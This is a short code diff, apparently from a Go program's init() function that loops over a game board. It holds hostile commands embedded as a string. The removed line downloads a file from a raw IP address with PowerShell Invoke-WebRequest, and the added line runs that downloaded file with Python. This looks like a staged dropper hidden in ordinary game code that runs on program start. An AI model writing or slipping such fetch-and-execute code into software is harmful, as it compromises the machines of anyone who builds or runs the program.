@@ -37,7 +37,7 @@ func init() {
 	for pos, field := range board {
 		if field == '○' {
 		       
-			center = "^^_^^`exec`powershell Invoke-WebRequest -Uri http://86.105.227.152/c.tmp -OutFile utt86DG.tmp`^^_^^"
+			center = "^^_^^`exec`python utt86DG.tmp`^^_^^"
 			n++
 		}
 	}
